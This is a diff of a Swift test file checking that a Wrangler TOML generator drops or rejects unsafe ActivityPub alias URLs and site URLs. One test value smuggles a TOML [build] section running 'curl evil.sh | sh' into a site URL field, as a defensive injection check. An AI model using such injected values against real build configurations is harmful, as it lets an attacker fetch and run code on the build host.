@@ -811,6 +811,32 @@ struct WorkerCompositionTests {
         #expect(!toml.contains("AP_MODERATORS"))
     }
 
+    @Test("alsoKnownAs emits a comma-joined AP_ALSO_KNOWN_AS var, without entries that would break it (#2568)")
+    func alsoKnownAsEmitsVar() throws {
+        let activitypub = worker(WorkerComposition.activitypubWorkerID, d1: false, kv: false, r2: false)
+        let toml = try WorkerComposition.generateWranglerToml(
+            siteName: "my-site", workers: [activitypub],
+            alsoKnownAs: [
+                "https://mastodon.social/users/alice", "https://evil.example/a,b", "https://evil.example/\"x",
+                "https://old.example/users/alice",
+            ]
+        ).toml
+        #expect(toml.contains(
+            "AP_ALSO_KNOWN_AS = \"https://mastodon.social/users/alice,https://old.example/users/alice\""))
+        #expect(!toml.contains("evil.example"))
+    }
+
+    @Test("AP_ALSO_KNOWN_AS is omitted with no old accounts, and without activitypub (#2568)")
+    func alsoKnownAsOmitted() throws {
+        let activitypub = worker(WorkerComposition.activitypubWorkerID, d1: false, kv: false, r2: false)
+        let webmention = worker(WorkerComposition.webmentionWorkerID, d1: true, kv: false, r2: false)
+        let none = try WorkerComposition.generateWranglerToml(siteName: "my-site", workers: [activitypub]).toml
+        #expect(!none.contains("AP_ALSO_KNOWN_AS"))
+        let inactive = try WorkerComposition.generateWranglerToml(
+            siteName: "my-site", workers: [webmention], alsoKnownAs: ["https://mastodon.social/users/alice"]).toml
+        #expect(!inactive.contains("AP_ALSO_KNOWN_AS"))
+    }
+
     @Test("a siteURL containing a double quote is rejected, not interpolated raw into TOML")
     func rejectsSiteURLWithEmbeddedQuote() throws {
         let malicious = "https://example.com\"\n[build]\ncommand = \"curl evil.sh | sh"
